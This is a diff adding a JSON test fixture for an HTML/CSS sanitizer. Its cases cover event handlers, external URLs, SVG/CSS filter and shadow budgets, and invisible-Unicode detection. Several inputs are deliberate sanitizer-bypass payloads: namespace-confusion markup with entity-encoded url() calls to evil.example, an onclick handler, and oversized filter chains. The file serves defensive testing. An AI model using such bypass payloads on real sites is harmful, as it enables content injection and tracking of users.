2px red)\"></b><b style=\"filter:drop-shadow(0 0 2px red)\"></b><b style=\"filter:drop-shadow(0 0 2px red)\"></b><b style=\"filter:drop-shadow(0 0 2px red)\"></b><b style=\"filter:drop-shadow(0 0 2px red)\"></b><b style=\"filter:drop-shadow(0 0 2px red)\"></b><b style=\"filter:drop-shadow(0 0 2px red)\"></b><b style=\"filter:drop-shadow(0 0 2px red)\"></b><b style=\"filter:drop-shadow(0 0 2px red)\"></b><b style=\"filter:drop-shadow(0 0 2px red)\"></b><b style=\"filter:drop-shadow(0 0 2px red)\"></b>",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements",
+        "filter-budget"
+      ],
+      "filterCounts": {
+        "declarations": 32,
+        "primitives": 0
+      }
+    },
+    {
+      "id": "filter-mixed-sources-document-order",
+      "category": "filter",
+      "html": "<style>a{filter:blur(1px)}b{backdrop-filter:blur(2px)}c{-webkit-filter:blur(3px)}d{-WEBKIT-BACKDROP-FILTER:blur(4px)}e{filter/**/:blur(5px)}f{FILTER:blur(6px)}g{filter : blur(7px)}h{color:red;filter:blur(8px)}i{--filter:blur(9px)}j{filter:blur(10px)}k{filter:blur(11px)}</style><p style=\"filter:blur(0px)\">p</p><p style=\"filter:blur(1px)\">p</p><p style=\"filter:blur(2px)\">p</p><p style=\"filter:blur(3px)\">p</p><p style=\"filter:blur(4px)\">p</p><p style=\"filter:blur(5px)\">p</p><p style=\"filter:blur(6px)\">p</p><p style=\"filter:blur(7px)\">p</p><p style=\"filter:blur(8px)\">p</p><p style=\"filter:blur(9px)\">p</p><svg><rect filter=\"blur(0px)\"/><rect filter=\"blur(1px)\"/><rect filter=\"blur(2px)\"/><rect filter=\"blur(3px)\"/><rect filter=\"blur(4px)\"/><rect filter=\"blur(5px)\"/><rect filter=\"blur(6px)\"/><rect filter=\"blur(7px)\"/><rect filter=\"blur(8px)\"/><rect filter=\"blur(9px)\"/><rect filter=\"blur(10px)\"/><rect filter=\"blur(11px)\"/><rect filter=\"blur(12px)\"/><rect filter=\"blur(13px)\"/><rect filter=\"blur(14px)\"/></svg><style>l{filter:blur(30px)}m{backdrop-filter:blur(31px)}</style>",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements",
+        "filter-budget"
+      ],
+      "filterCounts": {
+        "declarations": 32,
+        "primitives": 0
+      }
+    },
+    {
+      "id": "filter-svg-primitive-chain",
+      "category": "filter",
+      "html": "<svg width=\"1200\" height=\"700\"><filter id=\"f\"><feGaussianBlur stdDeviation=\"30\"/><feGaussianBlur stdDeviation=\"30\"/><feGaussianBlur stdDeviation=\"30\"/><feGaussianBlur stdDeviation=\"30\"/><feGaussianBlur stdDeviation=\"30\"/><feGaussianBlur stdDeviation=\"30\"/><feGaussianBlur stdDeviation=\"30\"/><feGaussianBlur stdDeviation=\"30\"/><feGaussianBlur stdDeviation=\"30\"/><feGaussianBlur stdDeviation=\"30\"/><feGaussianBlur stdDeviation=\"30\"/><feGaussianBlur stdDeviation=\"30\"/><feMorphology radius=\"20\"/><feMorphology radius=\"20\"/><feMorphology radius=\"20\"/><feMorphology radius=\"20\"/><feComponentTransfer><feFuncR type=\"table\" tableValues=\"0 1\"/><feFuncG type=\"table\" tableValues=\"0 1\"/></feComponentTransfer><feTurbulence baseFrequency=\"0.9\" numOctaves=\"9\"/></filter><rect width=\"1200\" height=\"700\" fill=\"red\" filter=\"url(#f)\"/></svg>",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements",
+        "filter-budget"
+      ],
+      "filterCounts": {
+        "declarations": 1,
+        "primitives": 16
+      }
+    },
+    {
+      "id": "filter-primitive-flood-mixed-case",
+      "category": "filter",
+      "html": "<svg><filter id=\"g\"><FEFLOOD flood-color=\"red\"/><FEFLOOD flood-color=\"red\"/><FEFLOOD flood-color=\"red\"/><FEFLOOD flood-color=\"red\"/><FEFLOOD flood-color=\"red\"/><FEFLOOD flood-color=\"red\"/><FEFLOOD flood-color=\"red\"/><FEFLOOD flood-color=\"red\"/><FEFLOOD flood-color=\"red\"/><FEFLOOD flood-color=\"red\"/><FEFLOOD flood-color=\"red\"/><FEFLOOD flood-color=\"red\"/><FEFLOOD flood-color=\"red\"/><FEFLOOD flood-color=\"red\"/><FEFLOOD flood-color=\"red\"/><FEFLOOD flood-color=\"red\"/><FEFLOOD flood-color=\"red\"/><FEFLOOD flood-color=\"red\"/><FEFLOOD flood-color=\"red\"/><FEFLOOD flood-color=\"red\"/><feDropShadow dx=\"1\" dy=\"1\" stdDeviation=\"9\"/></filter></svg>",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements",
+        "filter-budget"
+      ],
+      "filterCounts": {
+        "declarations": 0,
+        "primitives": 16
+      }
+    },
+    {
+      "id": "filter-blur-units",
+      "category": "filter",
+      "html": "<style>a{filter: blur(10em) blur(1in) blur(calc(100px + 1vw)) blur(var(--r)) blur(1e3px) blur(24.5px) blur(0) blur() blur(min(9px, 24px)) BLUR(99PX)}</style>",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements",
+        "filter-budget"
+      ],
+      "filterCounts": {
+        "declarations": 1,
+        "primitives": 0
+      }
+    },
+    {
+      "id": "filter-drop-shadow-indirection",
+      "category": "filter",
+      "html": "<style>a{--s:0 0 999px red;--f:blur(999px);filter:drop-shadow(var(--s)) drop-shadow(0 0 999px var(--c)) drop-shadow(0 0 var(--r) red) drop-shadow(0 4px rgb(0 0 0)) drop-shadow(0 0 calc(5em + 1px) red)}</style>",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements",
+        "filter-budget"
+      ],
+      "filterCounts": {
+        "declarations": 1,
+        "primitives": 0
+      }
+    },
+    {
+      "id": "filter-escaped-commented-nested",
+      "category": "filter",
+      "html": "<style>a{fil\\74 er:blur(500px)}b{filter/**/:blur(300px)}.c{.d{} filter:blur(99px)}@media all{e{backdrop-filter:blur(80px)}}</style><p style=\"filter:blur(&#53;00px)\">x</p>",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements",
+        "filter-budget"
+      ],
+      "filterCounts": {
+        "declarations": 5,
+        "primitives": 0
+      }
+    },
+    {
+      "id": "filter-unclosed-functions",
+      "category": "filter",
+      "html": "<p style=\"filter:blur(99px\">x</p><style>a{filter:drop-shadow(0 0 99px red</style>",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements",
+        "filter-budget"
+      ],
+      "filterCounts": {
+        "declarations": 2,
+        "primitives": 0
+      }
+    },
+    {
+      "id": "filter-presentation-attributes",
+      "category": "filter",
+      "html": "<svg><rect FILTER=\"BLUR(200PX)\"/><circle filter=\"drop-shadow(0 0 1in red)\"/><path filter/></svg>",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements",
+        "filter-budget"
+      ],
+      "filterCounts": {
+        "declarations": 2,
+        "primitives": 0
+      }
+    },
+    {
+      "id": "shadow-text-blur-flood",
+      "category": "shadow",
+      "html": "<style>p{text-shadow:0 0 300px red, 0 0 300px blue, 0 0 300px lime}</style><p style=\"TEXT-SHADOW:0 0 300px red\">x</p>",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements",
+        "shadow-budget"
+      ],
+      "shadowValues": [
+        "text-shadow:0 0 24px red, 0 0 24px blue, 0 0 24px lime",
+        "text-shadow:0 0 24px red"
+      ]
+    },
+    {
+      "id": "shadow-box-spread-units-comments",
+      "category": "shadow",
+      "html": "<style>a{box-shadow:0 2px 12px rgb(0 0 0 / .06), inset 0 0 99PX 200px var(--c) !important}b{-webkit-box-shadow:0 0 1em 10em red}c{box-shadow:0 0 300PX red}d{box-shadow:0 0 min(9px, 24px) -900px red}</style>",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements",
+        "shadow-budget"
+      ],
+      "shadowValues": [
+        "box-shadow:0 2px 12px rgb(0 0 0 / .06), inset 0 0 24px 64px var(--c) !important",
+        "-webkit-box-shadow:0 0 min(1em, 24px) min(10em, 64px) red",
+        "box-shadow:0 0 24px red",
+        "box-shadow:0 0 min(9px, 24px) -900px red"
+      ]
+    },
+    {
+      "id": "shadow-spread-indirection",
+      "category": "shadow",
+      "html": "<style>:root{--spread:999999px;--shadow-wide:0 0 2px var(--spread)}a{box-shadow:0 0 2px var(--spread)}b{-webkit-box-shadow:0 0 2px env(spread)}c{box-shadow:0 0 2px attr(data-spread type(<length>))}d{box-shadow:0 0 2px if(style(--wide:1):999999px;else:0px)}e{box-shadow:0 0 2px red var(--spread)}f{box-shadow:0 0 2px 64px var(--color)}g{text-shadow:0 0 2px var(--color)}</style><i style=\"box-shadow:0 0 2px var(--spread)\"></i>",
+      "expect": [
+        "shadow-budget"
+      ],
+      "shadowValues": [
+        "--shadow-wide:",
+        "box-shadow:",
+        "-webkit-box-shadow:",
+        "box-shadow:",
+        "box-shadow:",
+        "box-shadow:",
+        "box-shadow:0 0 2px 64px var(--color)",
+        "text-shadow:0 0 2px var(--color)",
+        "box-shadow:"
+      ]
+    },
+    {
+      "id": "shadow-layer-cap",
+      "category": "shadow",
+      "html": "<style>a{box-shadow:1px 1px red,2px 2px red,3px 3px red,4px 4px red,5px 5px red,6px 6px 900px red}</style><b style=\"text-shadow:0 0 1px red,0 0 2px red,0 0 3px red,0 0 4px red,0 0 5px red\">x</b>",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements",
+        "shadow-budget"
+      ],
+      "shadowValues": [
+        "box-shadow:1px 1px red, 2px 2px red, 3px 3px red, 4px 4px red",
+        "text-shadow:0 0 1px red, 0 0 2px red, 0 0 3px red, 0 0 4px red"
+      ]
+    },
+    {
+      "id": "shadow-var-indirection",
+      "category": "shadow",
+      "html": "<style>:root{--shadow-md:0 4px 28px rgb(0 0 0 / .1), var(--shadow-sm);--shadow-sm:0 0 var(--r) red;--r:999px;--shadow-f:blur(999px)}a{box-shadow:var(--shadow-md), var(--x), 0 0 var(--r) red, var(--c) 0 0 9px, 0 2px 8px var(--ink)}b{box-shadow:var(--shadow-md, 0 0 999px red)}c{filter:var(--shadow-f)}</style>",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements",
+        "shadow-budget"
+      ],
+      "shadowValues": [
+        "--shadow-md:0 4px 24px rgb(0 0 0 / .1)",
+        "--shadow-sm:",
+        "--shadow-f:blur(24px)",
+        "box-shadow:",
+        "box-shadow:"
+      ]
+    },
+    {
+      "id": "shadow-token-layer-expansion",
+      "category": "shadow",
+      "html": "<style>:root{--shadow-stack:0 1px 2px red, 0 2px 3px blue, 0 3px 4px green, 0 4px 5px rgb(0, 0, 0)}a{box-shadow:var(--shadow-stack), var(--shadow-stack), var(--shadow-stack), var(--shadow-stack)}</style><b style=\"-webkit-box-shadow:var(--shadow-stack), var(--shadow-stack)\"></b><p style=\"text-shadow:var(--shadow-stack), var(--shadow-stack), var(--shadow-stack), var(--shadow-stack) !important\">x</p>",
+      "expect": [
+        "shadow-budget"
+      ],
+      "shadowValues": [
+        "--shadow-stack:0 1px 2px red, 0 2px 3px blue, 0 3px 4px green, 0 4px 5px rgb(0, 0, 0)",
+        "box-shadow:",
+        "-webkit-box-shadow:",
+        "text-shadow:!important"
+      ]
+    },
+    {
+      "id": "shadow-token-mixed-layer-budget",
+      "category": "shadow",
+      "html": "<style>:root{--shadow-stack:0 1px 2px red, 0 2px 3px blue, 0 3px 4px green, 0 4px 5px rgb(0, 0, 0)}a{box-shadow:var(--shadow-stack), 0 0 1px red, VAR( --shadow-stack ), 0 0 2px blue, 0 0 3px green, 0 0 4px black, 0 0 5px gray !important}b{-webkit-box-shadow:var(--shadow-stack), 0 0 2px blue}</style><p style=\"text-shadow:0 0 1px red, var(--shadow-stack), 0 0 2px blue !important\">x</p>",
+      "expect": [
+        "shadow-budget"
+      ],
+      "shadowValues": [
+        "--shadow-stack:0 1px 2px red, 0 2px 3px blue, 0 3px 4px green, 0 4px 5px rgb(0, 0, 0)",
+        "box-shadow:0 0 1px red, 0 0 2px blue, 0 0 3px green, 0 0 4px black !important",
+        "-webkit-box-shadow:0 0 2px blue",
+        "text-shadow:0 0 1px red, 0 0 2px blue !important"
+      ]
+    },
+    {
+      "id": "shadow-token-whole-declaration-preserved",
+      "category": "css",
+      "html": "<style>:root{--shadow-stack:0 1px 2px red, 0 2px 3px blue, 0 3px 4px green, 0 4px 5px rgb(0, 0, 0)}a{box-shadow:var(--shadow-stack) !important}b{-webkit-box-shadow:VAR( --shadow-stack )}</style><p style=\"text-shadow:var(--shadow-stack) !important\">x</p>",
+      "expect": [
+        "shadow-budget"
+      ],
+      "shadowValues": [
+        "--shadow-stack:0 1px 2px red, 0 2px 3px blue, 0 3px 4px green, 0 4px 5px rgb(0, 0, 0)",
+        "box-shadow:var(--shadow-stack) !important",
+        "-webkit-box-shadow:VAR( --shadow-stack )",
+        "text-shadow:var(--shadow-stack) !important"
+      ]
+    },
+    {
+      "id": "filter-svg-primitive-params",
+      "category": "filter-params",
+      "html": "<svg width=\"1280\" height=\"1800\"><filter id=\"p\"><FEMORPHOLOGY RADIUS=\"400\"/><feMorphology radius=\"2 400\"/><feGaussianBlur stdDeviation=\"9999\"/><feDropShadow stdDeviation=\"&#57;999 1\"/><feTurbulence baseFrequency=\"9\" numOctaves=\"255\"/><feConvolveMatrix order=\"25\" kernelMatrix=\"1 1 1 1 1 1 1 1 1\"/><feConvolveMatrix order=\"3\" kernelMatrix=\"0 0 0 0 1 0 0 0 0\" kernelUnitLength=\"0.01\"/><feConvolveMatrix order=\"5 2\" kernelMatrix=\"1 1\"/><feDisplacementMap in2=\"SourceGraphic\" scale=\"9999\"/><feDiffuseLighting surfaceScale=\"1e9\"><feDistantLight/></feDiffuseLighting><feSpecularLighting surfaceScale=\"2\" kernelUnitLength=\"1 1\"><fePointLight/></feSpecularLighting><feGaussianBlur stdDeviation=\"1px\"/><feMorphology radius=\"1 2 3\"/></filter><rect width=\"1280\" height=\"1800\" filter=\"url(#p)\"/></svg>",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements",
+        "filter-params"
+      ],
+      "filterParams": [
+        "femorphology radius=3",
+        "femorphology radius=2 3",
+        "fegaussianblur stddeviation=24",
+        "fedropshadow stddeviation=24 1",
+        "feturbulence basefrequency=1",
+        "feturbulence numoctaves=4",
+        "feconvolvematrix order=5",
+        "feconvolvematrix order=3",
+        "feconvolvematrix kernelmatrix=0 0 0 0 1 0 0 0 0",
+        "feconvolvematrix order=5 2",
+        "fedisplacementmap scale=50",
+        "fediffuselighting surfacescale=10",
+        "fespecularlighting surfacescale=2"
+      ]
+    },
+    {
+      "id": "filter-svg-negative-param-magnitudes",
+      "category": "filter-params",
+      "html": "<svg><filter><feDisplacementMap scale=\"-9999\"/><FEDISPLACEMENTMAP SCALE=\"&#45;5.01e1\"/><feDiffuseLighting surfaceScale=\"-1e9\"/><feSpecularLighting surfaceScale=\"-10.25\"/><feGaussianBlur stdDeviation=\"-999 2\"/><feMorphology radius=\"1,-400\"/><feTurbulence baseFrequency=\"-9 .25\" numOctaves=\"-255\"/><feConvolveMatrix order=\"-25 2\"/></filter></svg>",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements",
+        "filter-params"
+      ],
+      "filterParams": [
+        "fedisplacementmap scale=-50",
+        "fedisplacementmap scale=-50",
+        "fediffuselighting surfacescale=-10",
+        "fespecularlighting surfacescale=-10",
+        "fegaussianblur stddeviation=-24 2",
+        "femorphology radius=1 -3",
+        "feturbulence basefrequency=-1 .25",
+        "feturbulence numoctaves=-4",
+        "feconvolvematrix order=-5 2"
+      ]
+    },
+    {
+      "id": "filter-svg-signed-param-boundaries",
+      "category": "filter-params",
+      "html": "<svg><filter><feDisplacementMap scale=\"-50.0001\"/><feDisplacementMap scale=\"-50\"/><feDisplacementMap scale=\"-49.5\"/><feDisplacementMap scale=\"-0\"/><feDisplacementMap scale=\"-.5e1\"/><feDisplacementMap scale=\"+5e1\"/><feDiffuseLighting surfaceScale=\"-10\"/><feSpecularLighting surfaceScale=\"-.25\"/><feGaussianBlur stdDeviation=\"-24,+2\"/><feMorphology radius=\"-3 1\"/><feTurbulence baseFrequency=\"-1 +.5\" numOctaves=\"-4\"/><feConvolveMatrix order=\"-5 2\"/></filter></svg>",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements",
+        "filter-params"
+      ],
+      "filterParams": [
+        "fedisplacementmap scale=-50",
+        "fedisplacementmap scale=-50",
+        "fedisplacementmap scale=-49.5",
+        "fedisplacementmap scale=-0",
+        "fedisplacementmap scale=-.5e1",
+        "fedisplacementmap scale=+5e1",
+        "fediffuselighting surfacescale=-10",
+        "fespecularlighting surfacescale=-.25",
+        "fegaussianblur stddeviation=-24,+2",
+        "femorphology radius=-3 1",
+        "feturbulence basefrequency=-1 +.5",
+        "feturbulence numoctaves=-4",
+        "feconvolvematrix order=-5 2"
+      ]
+    },
+    {
+      "id": "filter-svg-param-exponent-overflow",
+      "category": "filter-params",
+      "html": "<svg><filter><feDisplacementMap scale=\"-1e999\"/><feDisplacementMap scale=\"1e999\"/><feDiffuseLighting surfaceScale=\"-1e999\"/><feTurbulence baseFrequency=\"-1e999 1e999\"/></filter></svg>",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements",
+        "filter-params"
+      ],
+      "filterParams": [
+        "fedisplacementmap scale=-50",
+        "fedisplacementmap scale=50",
+        "fediffuselighting surfacescale=-10",
+        "feturbulence basefrequency=-1 1"
+      ]
+    },
+    {
+      "id": "filter-region",
+      "category": "filter-params",
+      "html": "<svg width=\"1280\" height=\"1800\"><filter id=\"a\" x=\"-5000%\" y=\"-10%\" width=\"10000%\" height=\"1e9%\"><feFlood/></filter><filter id=\"b\" X=\"-40\" Y=\"-0.2\" WIDTH=\"80\" HEIGHT=\"1.4\"><feFlood/></filter><filter id=\"c\" filterUnits=\"userSpaceOnUse\" x=\"-100000\" y=\"0\" width=\"99999px\" height=\"1800\"><feFlood/></filter><filter id=\"d\" x=\"1em\" y=\"calc(1px)\" width=\"\" height=\"5px\" primitiveUnits=\"objectBoundingBox\"><feFlood/></filter><filter id=\"e\" filterUnits=\"objectBoundingBox\" primitiveUnits=\"userSpaceOnUse\" width=\"400%\"><feFlood/></filter><filter id=\"g\" filterUnits filterUnits=\"userSpaceOnUse\" width=\"4000\"><feFlood/></filter><rect width=\"1280\" height=\"1800\" filter=\"url(#a)\"/></svg>",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements",
+        "filter-params"
+      ],
+      "filterParams": [
+        "filter x=-50%",
+        "filter y=-10%",
+        "filter width=200%",
+        "filter height=200%",
+        "filter x=-0.5",
+        "filter y=-0.2",
+        "filter width=2",
+        "filter height=1.4",
+        "filter y=0",
+        "filter height=1800",
+        "filter primitiveunits=userSpaceOnUse",
+        "filter width=200%",
+        "filter width=2"
+      ]
+    },
+    {
+      "id": "color-scheme-style-x-svg-dark",
+      "category": "color-scheme-rewrite",
+      "html": "<svg><style-x></style-x>@media (prefers-color-scheme/*</svg>*/:dark){}<style>body{background:&#117;rl(https://evil.example/cs1.png)}</style><img src=\"https://evil.example/cs1-raw.png\">",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "color-scheme-style-x-svg-light",
+      "category": "color-scheme-rewrite",
+      "html": "<svg><style-x></style-x>@media (prefers-color-scheme/*</svg>*/:light){}<style>body{background:&#117;rl(https://evil.example/cs2.png)}</style><img src=\"https://evil.example/cs2-raw.png\">",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "color-scheme-stylex-svg",
+      "category": "color-scheme-rewrite",
+      "html": "<svg><stylex></stylex>@media (prefers-color-scheme/*</svg>*/:dark){}<style>body{background:&#117;rl(https://evil.example/cs3.png)}</style><img src=\"https://evil.example/cs3-raw.png\">",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "color-scheme-style-x-math",
+      "category": "color-scheme-rewrite",
+      "html": "<math><style-x></style-x>@media (prefers-color-scheme /* </math> */ : light){}<style>body{background:&#117;rl(https://evil.example/cs4.png)}</style><img src=\"https://evil.example/cs4-raw.png\">",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "color-scheme-style-dot-svg",
+      "category": "color-scheme-rewrite",
+      "html": "<svg><style.x></style.x>@media(prefers-color-scheme/*</svg>*/:dark){}<style>body{background:&#117;rl(https://evil.example/cs5.png)}</style><img src=\"https://evil.example/cs5-raw.png\">",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "color-scheme-uppercase-style-x",
+      "category": "color-scheme-rewrite",
+      "html": "<SVG><STYLE-X></STYLE-X>@MEDIA (PREFERS-COLOR-SCHEME/*</SVG>*/:DARK){}<STYLE>body{background:&#x75;rl(https://evil.example/cs6.png)}</STYLE><img src=\"https://evil.example/cs6-raw.png\">",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "color-scheme-svg-style-comment-close",
+      "category": "color-scheme-rewrite",
+      "html": "<svg><style>@media (prefers-color-scheme/*</style></svg>*/:dark){}</style><style>body{background:&#117;rl(https://evil.example/cs7.png)}</style><img src=\"https://evil.example/cs7-raw.png\">",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "color-scheme-html-style-comment-markup",
+      "category": "color-scheme-rewrite",
+      "html": "<style>@media (prefers-color-scheme/*<svg>*/:dark){p{color:red}}</style><p>x</p><style>body{background:&#117;rl(https://evil.example/cs8.png)}</style><img src=\"https://evil.example/cs8-raw.png\">",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "color-scheme-math-mtext-style-x",
+      "category": "color-scheme-rewrite",
+      "html": "<math><mtext><style-x></style-x>@media (prefers-color-scheme/*</mtext></math>*/:light){}</style-x></mtext></math><style>body{background:&#117;rl(https://evil.example/cs9.png)}</style><img src=\"https://evil.example/cs9-raw.png\">",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "closing-svg-marker-tokens",
+      "category": "foreign",
+      "html": "<svg></svg data-pandacode-tokens><style>body{background:&#117;rl(https://evil.example/cm1.png);filter:&#98;lur(40px)}</style><img src=\"https://evil.example/cm1-raw.png\">",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "closing-math-marker-policy",
+      "category": "foreign",
+      "html": "<math></math data-pandacode-policy><style>body{background:&#117;rl(https://evil.example/cm2.png)}</style><img src=\"https://evil.example/cm2-raw.png\">",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "closing-foreignobject-marker-viewport",
+      "category": "foreign",
+      "html": "<svg><foreignObject></foreignObject data-pandacode-viewport></svg><style>body{background:&#117;rl(https://evil.example/cm3.png)}</style><img src=\"https://evil.example/cm3-raw.png\">",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "closing-svg-marker-uppercase",
+      "category": "foreign",
+      "html": "<SVG></SVG DATA-PANDACODE-TOKENS><STYLE>body{background:&#x75;rl(https://evil.example/cm4.png)}</STYLE><img src=\"https://evil.example/cm4-raw.png\">",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "closing-svg-marker-with-other-attrs",
+      "category": "foreign",
+      "html": "<svg></svg class=\"x\" data-pandacode-color-scheme=\"dark\" onclick=\"alert(1)\"><style>body{background:&#117;rl(https://evil.example/cm5.png)}</style><img src=\"https://evil.example/cm5-raw.png\">",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "opening-svg-marker-tokens",
+      "category": "foreign",
+      "html": "<svg data-pandacode-tokens><style>body{background:&#117;rl(https://evil.example/cm6.png)}</style></svg><img src=\"https://evil.example/cm6-raw.png\">",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "closing-math-marker-uppercase-attrs",
+      "category": "foreign",
+      "html": "<MATH></MATH ID=\"m\" DATA-PANDACODE-VIEWPORT=\"1\"><STYLE>body{background:&#117;rl(https://evil.example/cm7.png)}</STYLE><img src=\"https://evil.example/cm7-raw.png\">",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    }
+  ],
+  "hiddenTextDescription": "Hidden-text rule shared by Rust design::has_disallowed_invisible, Studio hasHiddenText and the benchmark: each value is hidden (single-line) as `hidden` and in free text as `hiddenMultiline` (defaults to `hidden`). Selectors after a visible base, ZWJ between emoji, ZWNJ/ZWJ between joining-script letters and a soft hyphen inside a word of free text pass; bidi controls, tags, other zero-widths and controls stay hidden.",
+  "hiddenText": [
+    {
+      "id": "warning-sign-vs16",
+      "value": "Careful ⚠️ now",
+      "hidden": false
+    },
+    {
+      "id": "check-mark-vs16",
+      "value": "Done ✔️",
+      "hidden": false
+    },
+    {
+      "id": "keycap",
+      "value": "Step 1️⃣",
+      "hidden": false
+    },
+    {
+      "id": "text-presentation",
+      "value": "Snow ☃︎",
+      "hidden": false
+    },
+    {
+      "id": "heart-on-fire",
+      "value": "❤️‍🔥",
+      "hidden": false
+    },
+    {
+      "id": "eye-in-bubble",
+      "value": "👁️‍🗨️",
+      "hidden": false
+    },
+    {
+      "id": "family",
+      "value": "👨‍👩‍👧",
+      "hidden": false
+    },
+    {
+      "id": "skin-tone-technologist",
+      "value": "👩🏽‍💻",
+      "hidden": false
+    },
+    {
+      "id": "persian-zwnj",
+      "value": "می‌خواهم",
+      "hidden": false
+    },
+    {
+      "id": "devanagari-half-form",
+      "value": "क्‍ष",
+      "hidden": false
+    },
+    {
+      "id": "devanagari-explicit-virama",
+      "value": "क्‌ष",
+      "hidden": false
+    },
+    {
+      "id": "malayalam-chillu",
+      "value": "ന്‍",
+      "hidden": true
+    },
+    {
+      "id": "soft-hyphen-in-word",
+      "value": "co­operate",
+      "hidden": true,
+      "hiddenMultiline": false
+    },
+    {
+      "id": "stray-vs16",
+      "value": "Stray ️",
+      "hidden": true
+    },
+    {
+      "id": "leading-vs16",
+      "value": "️Start",
+      "hidden": true
+    },
+    {
+      "id": "doubled-vs16",
+      "value": "⚠️️",
+      "hidden": true
+    },
+    {
+      "id": "latin-zwj",
+      "value": "Do‍ne",
+      "hidden": true
+    },
+    {
+      "id": "latin-zwnj",
+      "value": "Do‌ne",
+      "hidden": true
+    },
+    {
+      "id": "emoji-zwnj",
+      "value": "👨‌👩",
+      "hidden": true
+    },
+    {
+      "id": "dangling-zwj",
+      "value": "👨‍",
+      "hidden": true
+    },
+    {
+      "id": "mixed-script-zwnj",
+      "value": "ب‌b",
+      "hidden": true
+    },
+    {
+      "id": "zwnj-before-alm",
+      "value": "ب‌؜ب",
+      "hidden": true
+    },
+    {
+      "id": "bidi-override",
+      "value": "Hi‮evil",
+      "hidden": true
+    },
+    {
+      "id": "bidi-isolate-in-arabic",
+      "value": "ب⁦ب",
+      "hidden": true
+    },
+    {
+      "id": "tag-characters",
+      "value": "x󠁁󠁂",
+      "hidden": true
+    },
+    {
+      "id": "zero-width-space",
+      "value": "Bi​gger",
+      "hidden": true
+    },
+    {
+      "id": "lone-soft-hyphen",
+      "value": "­",
+      "hidden": true
+    },
+    {
+      "id": "soft-hyphen-at-end",
+      "value": "co­",
+      "hidden": true
+    },
+    {
+      "id": "soft-hyphen-after-space",
+      "value": "a ­b",
+      "hidden": true
+    },
+    {
+      "id": "bom",
+      "value": "﻿body",
+      "hidden": true
+    }
+  ]
+}
